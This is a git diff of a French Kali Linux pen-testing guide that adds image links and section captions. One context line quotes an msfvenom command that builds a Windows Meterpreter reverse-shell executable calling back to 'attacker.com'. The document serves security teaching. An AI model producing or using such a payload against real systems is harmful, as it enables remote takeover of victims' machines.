@@ -2,6 +2,8 @@
 
 > Guide complet pour maîtriser Kali Linux 2025 - Distribution Linux de cybersécurité et de pen-testing.
 
+![Kali Linux Logo](images/kali_logo.png)
+
 **Version** : 2025.1  
 **Dernière mise à jour** : Avril 2026  
 **Auteur** : Security Team
@@ -267,6 +269,10 @@ npm install -g nom-du-package
 
 ## 🔍 Reconnaissance
 
+> Première phase d'un test de pénétration - collecte d'informations sur la cible
+
+![Reconnaissance Tools](images/nmap_scan.png)
+
 ### OSINT (Open Source Intelligence)
 
 ```bash
@@ -337,7 +343,13 @@ ssh -v user@target.com
 
 ## 🔐 Tests de sécurité
 
+> Phase active du pen-testing - exploitation et validation des vulnérabilités
+
+![Metasploit Framework](images/metasploit_framework.png)
+
 ### Tests Web
+
+![Burp Suite Interface](images/burp_suite.png)
 
 ```bash
 # SQLMap - Injection SQL
@@ -405,6 +417,10 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=attacker.com LPORT=4444 -f exe
 ---
 
 ## 🌐 Outils réseau
+
+> Analyse et manipulation du trafic réseau
+
+![Wireshark Capture](images/wireshark_capture.png)
 
 ### Analyse de paquets
 
@@ -522,6 +538,10 @@ sudo apt update
 ---
 
 ## 💻 Ligne de commande
+
+> Maîtrise du shell Linux pour les opérations avancées
+
+![Terminal Commands](images/terminal_commands.png)
 
 ### Navigation & Fichiers
 
